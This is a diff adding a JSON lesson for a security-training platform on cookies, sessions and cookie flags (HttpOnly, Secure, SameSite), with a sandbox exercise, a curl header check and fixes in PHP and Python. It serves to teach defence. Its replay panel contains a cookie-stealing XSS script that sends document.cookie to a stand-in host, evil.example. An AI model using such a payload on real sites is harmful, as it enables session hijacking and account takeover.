@@ -1,0 +1,326 @@
+{
+  "_comment": "Lesson content for CyberGuard's Training Academy. Edit text here and restart the server. 'check' holds the secret answer and is never sent to the browser.",
+  "slug": "cookies-and-sessions",
+  "title": "Cookies and Sessions",
+  "difficulty": "intermediate",
+  "est_minutes": 16,
+  "summary": "How websites remember you, how attackers steal or ride on that memory, and the four cookie settings that stop them.",
+  "objectives": [
+    "Explain how a session cookie keeps you logged in",
+    "Describe session hijacking and CSRF",
+    "Choose the right HttpOnly, Secure, SameSite and lifetime settings",
+    "Read a Set-Cookie header and judge it"
+  ],
+  "steps": [
+    {
+      "key": "story",
+      "stage": "story",
+      "title": "Logged in as someone else",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Meera shops on shop.lab from a college library computer and closes the tab. Two hours later another student opens shop.lab on the same PC and is greeted with **\"Welcome back, Meera\"**: her address, orders and saved card are a click away."
+        },
+        {
+          "type": "text",
+          "text": "The same week, a comment on blog.lab contained a script that sent every reader's cookie to **evil.example**. Whoever holds a session cookie does not need a password at all."
+        }
+      ]
+    },
+    {
+      "key": "how",
+      "stage": "how",
+      "title": "Sessions, cookies and their flags",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "HTTP forgets you after every request. To remember a login, the server creates a **session** and gives the browser a long random **session ID** in a cookie. The browser sends it back with every request to that site."
+        },
+        {
+          "type": "code",
+          "lang": "http",
+          "title": "Server -> browser, then browser -> server",
+          "code": "Set-Cookie: PHPSESSID=8f3c2a91d0b4e7f6; Path=/; HttpOnly; Secure; SameSite=Lax\n\nGET /account HTTP/1.1\nHost: shop.lab\nCookie: PHPSESSID=8f3c2a91d0b4e7f6",
+          "highlight": [
+            1
+          ]
+        },
+        {
+          "type": "table",
+          "columns": [
+            "Setting",
+            "What it does",
+            "Stops"
+          ],
+          "rows": [
+            [
+              "HttpOnly",
+              "JavaScript cannot read the cookie (document.cookie does not show it)",
+              "Cookie theft through XSS"
+            ],
+            [
+              "Secure",
+              "Only sent over HTTPS",
+              "Sniffing on open Wi-Fi"
+            ],
+            [
+              "SameSite=Lax",
+              "Not sent on another site's form POSTs or background requests; still sent when you follow a normal link",
+              "CSRF (cross-site request forgery)"
+            ],
+            [
+              "SameSite=Strict",
+              "Never sent when you arrive from another site, even by a link",
+              "CSRF, but users arriving from links appear logged out"
+            ],
+            [
+              "Max-Age / Expires",
+              "How long the browser keeps it. Without it, the cookie dies when the browser closes",
+              "Sessions living for weeks"
+            ]
+          ],
+          "caption": ""
+        },
+        {
+          "type": "cards",
+          "items": [
+            {
+              "icon": "user-x",
+              "title": "Session hijacking",
+              "text": "Stealing a valid session ID (XSS, sniffing, malware) and using it as your own."
+            },
+            {
+              "icon": "mouse-pointer-click",
+              "title": "CSRF",
+              "text": "A malicious site makes YOUR browser send a request to a site you are logged in to, with your cookie attached."
+            },
+            {
+              "icon": "pin",
+              "title": "Session fixation",
+              "text": "The attacker plants a known session ID before you log in. Fixed by issuing a NEW ID at login."
+            }
+          ]
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Tokens are cookies too",
+          "text": "Many apps use a signed token (JWT) instead of a server-side session. CyberGuard does: its JWT lives in an HttpOnly cookie, and the same four settings apply."
+        }
+      ]
+    },
+    {
+      "key": "watch",
+      "stage": "watch",
+      "title": "Replay: stealing a session with XSS",
+      "check": {
+        "type": "replay_watched"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Watch how one unescaped comment and one missing flag hand over an account."
+        }
+      ],
+      "panel": {
+        "type": "replay",
+        "title": "Session hijacking",
+        "frames": [
+          {
+            "caption": "The attacker posts a comment that is really a script.",
+            "attacker": "Posts: <script>fetch('//evil.example/c?'+document.cookie)</script>",
+            "request": "",
+            "server": "blog.lab stores it without escaping",
+            "data": "",
+            "focus": "attacker",
+            "alert": true
+          },
+          {
+            "caption": "Meera, logged in, opens the post. Her browser runs the script as part of the page.",
+            "attacker": "",
+            "request": "GET /posts/five-password-tips",
+            "server": "Page includes the script",
+            "data": "",
+            "focus": "server",
+            "alert": false
+          },
+          {
+            "caption": "The cookie has no HttpOnly flag, so the script can read it and send it away.",
+            "attacker": "",
+            "request": "GET evil.example/c?PHPSESSID=8f3c2a91d0b4e7f6",
+            "server": "",
+            "data": "Meera's session ID leaks",
+            "focus": "request",
+            "alert": true
+          },
+          {
+            "caption": "The attacker puts that cookie in his own browser.",
+            "attacker": "Cookie: PHPSESSID=8f3c2a91d0b4e7f6",
+            "request": "",
+            "server": "Valid session: this is Meera",
+            "data": "",
+            "focus": "server",
+            "alert": true
+          },
+          {
+            "caption": "No password, no MFA prompt: he is Meera until the session ends. HttpOnly would have stopped step 3.",
+            "attacker": "",
+            "request": "",
+            "server": "",
+            "data": "Orders, address, saved card",
+            "focus": "data",
+            "alert": true
+          }
+        ],
+        "labels": {
+          "attacker": "Attacker",
+          "request": "Request",
+          "server": "shop.lab",
+          "data": "What is at risk"
+        }
+      }
+    },
+    {
+      "key": "try",
+      "stage": "try",
+      "title": "Set the cookie right",
+      "xp": 50,
+      "coins": 10,
+      "check": {
+        "type": "sandbox_result",
+        "goal": "cookie_secure"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "You choose how shop.lab sets its session cookie. The server then replays two normal visits and four attacks against your settings."
+        },
+        {
+          "type": "text",
+          "text": "Every attack must be blocked **and** customers must still be able to use the shop."
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Hint",
+          "text": "Strict sounds safest. Test it and read the email-link row."
+        }
+      ],
+      "panel": {
+        "type": "sandbox",
+        "sandbox": "cookie_flags",
+        "mode": "configure",
+        "title": "shop.lab session cookie"
+      }
+    },
+    {
+      "key": "detect",
+      "stage": "detect",
+      "title": "Judge shop.lab's real cookie",
+      "xp": 40,
+      "coins": 10,
+      "check": {
+        "type": "command_output",
+        "commands": [
+          "curl"
+        ],
+        "output_contains": [
+          "Set-Cookie: PHPSESSID"
+        ],
+        "success_text": "PHPSESSID=8f3c2a91d0b4e7f6; path=/ and nothing else: no HttpOnly, no Secure, no SameSite. Every attack in the sandbox works on the real shop."
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Look at the Set-Cookie header shop.lab actually sends, and compare it with what you chose in the sandbox."
+        },
+        {
+          "type": "code",
+          "lang": "bash",
+          "title": "The response headers",
+          "code": "curl -I http://shop.lab/",
+          "highlight": []
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "In a browser",
+          "text": "Press F12, open Application (Chrome) or Storage (Firefox), then Cookies. The HttpOnly, Secure and SameSite columns show the same flags."
+        }
+      ],
+      "panel": {
+        "type": "terminal",
+        "machine": "analyst-ws",
+        "cwd": "/home/trainee",
+        "title": "CyberGuard OS: analyst-ws",
+        "task": "Read the Set-Cookie header that shop.lab sends and check which flags are missing.",
+        "hints": [
+          "The cookie is in the response HEADERS.",
+          "-I shows only the headers.",
+          "Full command:  curl -I http://shop.lab/"
+        ]
+      }
+    },
+    {
+      "key": "defend",
+      "stage": "defend",
+      "title": "Fixing shop.lab's sessions",
+      "blocks": [
+        {
+          "type": "tabs",
+          "tabs": [
+            {
+              "label": "PHP: before",
+              "lang": "php",
+              "code": "session_start();   // defaults: PHPSESSID; path=/  (no flags)",
+              "tone": "bad"
+            },
+            {
+              "label": "PHP: fixed",
+              "lang": "php",
+              "code": "session_set_cookie_params([\n    'lifetime' => 0,          // gone when the browser closes\n    'path'     => '/',\n    'secure'   => true,       // HTTPS only\n    'httponly' => true,       // invisible to JavaScript\n    'samesite' => 'Lax',      // not sent on cross-site POSTs\n]);\nsession_start();\n// after a successful login:\nsession_regenerate_id(true);  // new ID, so a planted one is useless",
+              "tone": "good"
+            },
+            {
+              "label": "CyberGuard (Python)",
+              "lang": "python",
+              "code": "response.set_cookie(\n    key=settings.access_cookie_name,\n    value=create_access_token(user),\n    max_age=settings.access_token_minutes * 60,\n    httponly=True,                   # an XSS bug cannot steal it\n    secure=settings.cookie_secure,   # HTTPS only, when enabled\n    samesite=\"lax\",                  # CSRF defence\n)",
+              "tone": "good"
+            }
+          ]
+        },
+        {
+          "type": "cards",
+          "items": [
+            {
+              "icon": "refresh-cw",
+              "title": "New ID at login",
+              "text": "Always issue a fresh session ID after login and after a privilege change."
+            },
+            {
+              "icon": "timer",
+              "title": "Idle and absolute timeouts",
+              "text": "End sessions after inactivity, and after a maximum time even if active."
+            },
+            {
+              "icon": "log-out",
+              "title": "Real logout",
+              "text": "Destroy the session on the SERVER, not just the cookie in the browser."
+            },
+            {
+              "icon": "shield-check",
+              "title": "CSRF tokens too",
+              "text": "SameSite is a strong layer; a CSRF token on every form is the second one. CyberGuard uses both."
+            }
+          ]
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "In CyberGuard",
+          "text": "Changing your password or being promoted to admin bumps your token_version, so every old login token stops working at once."
+        }
+      ]
+    }
+  ]
+}
